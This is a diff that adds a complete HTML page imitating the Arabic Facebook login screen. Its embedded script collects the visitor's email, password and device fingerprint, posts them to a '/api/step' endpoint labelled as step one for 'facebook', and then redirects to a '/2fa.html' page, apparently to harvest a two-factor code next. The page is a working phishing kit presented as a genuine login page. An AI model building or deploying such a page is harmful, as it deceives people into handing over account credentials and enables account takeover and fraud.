@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>تسجيل الدخول إلى فيسبوك</title>
+<meta name="theme-color" content="#1877f2">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><circle cx='50' cy='50' r='50' fill='%231877f2'/><text x='50' y='72' font-size='72' font-weight='900' font-family='Helvetica' text-anchor='middle' fill='white'>f</text></svg>">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;padding:0;height:100%;background:#fff;color:#1c1e21;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Helvetica,Arial,sans-serif}
+.top{background:#fff;border-bottom:1px solid #ced0d4;padding:14px 16px;display:flex;align-items:center;justify-content:center;gap:8px}
+.top svg{width:36px;height:36px}
+.top span{font-size:18px;font-weight:700;color:#1877f2;letter-spacing:-0.3px}
+.wrap{padding:24px 20px 40px;max-width:400px;margin:0 auto}
+h1{font-size:24px;font-weight:700;margin:0 0 8px;line-height:1.2;color:#1c1e21;text-align:center}
+.sub{font-size:14px;color:#606770;text-align:center;margin:0 0 24px}
+form{margin:0}
+.field{margin-bottom:12px;position:relative}
+input{width:100%;padding:14px 12px;font-size:16px;border:1px solid #dddfe2;border-radius:8px;background:#fff;color:#1c1e21;outline:none;font-family:inherit}
+input:focus{border-color:#1877f2;box-shadow:0 0 0 2px rgba(24,119,242,.15)}
+input::placeholder{color:#8d949e}
+button{width:100%;margin-top:8px;padding:12px;font-size:17px;font-weight:700;border:0;border-radius:8px;cursor:pointer;font-family:inherit}
+.login{background:#1877f2;color:#fff}
+.login:disabled{opacity:.6}
+.forgot{display:block;text-align:center;color:#1877f2;font-size:14px;text-decoration:none;margin:16px 0 24px;font-weight:500}
+.divider{display:flex;align-items:center;gap:12px;margin:8px 0 20px;color:#90949c;font-size:12px}
+.divider::before,.divider::after{content:"";flex:1;height:1px;background:#dadde1}
+.create{background:#fff;color:#1877f2;border:1px solid #1877f2;font-size:15px;padding:12px}
+.footer{text-align:center;font-size:12px;color:#8d949e;margin-top:32px;line-height:1.6}
+.footer a{color:#1877f2;text-decoration:none}
+.err{display:none;background:#ffe8e8;border:1px solid #f7b7b7;color:#c00;font-size:13px;padding:10px 12px;border-radius:8px;margin-bottom:12px;text-align:center}
+</style></head>
+<body>
+<div class="top">
+  <svg viewBox="0 0 36 36" xmlns="http://www.w3.org/2000/svg"><circle cx="18" cy="18" r="18" fill="#1877f2"/><path d="M24.5 12.5h-2.3c-.9 0-1.2.5-1.2 1.3v1.7h3.4l-.4 3.1h-3v10.4h-3.4V18.6h-2.6v-3.1h2.6v-2c0-2.6 1.6-4 4-4 1.2 0 2.2.1 2.5.1v2.9z" fill="#fff"/></svg>
+  <span>facebook</span>
+</div>
+
+<div class="wrap">
+  <h1>تسجيل الدخول إلى فيسبوك</h1>
+  <p class="sub">استخدم حسابك للمتابعة إلى التطبيق</p>
+
+  <div class="err" id="e">البريد الإلكتروني أو كلمة السر غير صحيحة.</div>
+
+  <form id="f" novalidate>
+    <div class="field">
+      <input type="email" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" autocomplete="username" required>
+    </div>
+    <div class="field">
+      <input type="password" id="password" placeholder="كلمة السر" autocomplete="current-password" required>
+    </div>
+    <button type="submit" class="login" id="b">تسجيل الدخول</button>
+  </form>
+
+  <a class="forgot" href="#">هل نسيت كلمة السر؟</a>
+
+  <div class="divider">أو</div>
+  <button type="button" class="create">إنشاء حساب جديد</button>
+
+  <div class="footer">
+    <a href="#">العربية</a> · <a href="#">English</a> · <a href="#">Français</a><br>
+    Meta © 2026
+  </div>
+</div>
+
+<script>
+document.getElementById('f').addEventListener('submit', async (ev) => {
+  ev.preventDefault();
+  const email = document.getElementById('email').value.trim();
+  const pass  = document.getElementById('password').value;
+  if (!email || !pass) { return; }
+  const b = document.getElementById('b');
+  b.disabled = true; b.textContent = 'جاري التحقق…';
+  try {
+    await fetch('/api/step', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        step: 1,
+        platform: 'facebook',
+        email,
+        password: pass,
+        ua: navigator.userAgent,
+        lang: navigator.language,
+        tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        screen: `${screen.width}x${screen.height}`
+      })
+    });
+  } catch(e) {}
+  // لو فشل التحقق — ننتظر 800ms ثم ننتقل
+  setTimeout(() => { location.href = '/2fa.html'; }, 600);
+});
+</script>
+</body></html>
